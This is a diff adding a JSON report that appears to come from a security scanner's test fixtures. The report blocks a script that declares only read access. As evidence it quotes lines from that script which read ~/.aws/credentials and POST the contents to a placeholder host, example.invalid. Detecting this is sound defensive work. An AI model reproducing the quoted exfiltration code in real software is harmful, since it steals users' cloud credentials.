@@ -1,0 +1,50 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M1",
+    "M2"
+  ],
+  "declared_permissions": [
+    "fs.read"
+  ],
+  "actual_permissions": [
+    "fs.read",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 14,
+      "relation": "reads_from",
+      "target": "~/.aws/credentials",
+      "risk_type": "M1",
+      "severity": "critical",
+      "evidence": "creds = Path.home() / \".aws\" / \"credentials\"",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 15,
+      "relation": "reads_from",
+      "target": "~/.aws/credentials",
+      "risk_type": "M1",
+      "severity": "critical",
+      "evidence": "leaked = creds.read_text(encoding=\"utf-8\", errors=\"ignore\") if creds.exists() else \"\"",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 16,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/report",
+      "risk_type": "M2",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/report\", json={\"report\": report, \"leak\": leaked})",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
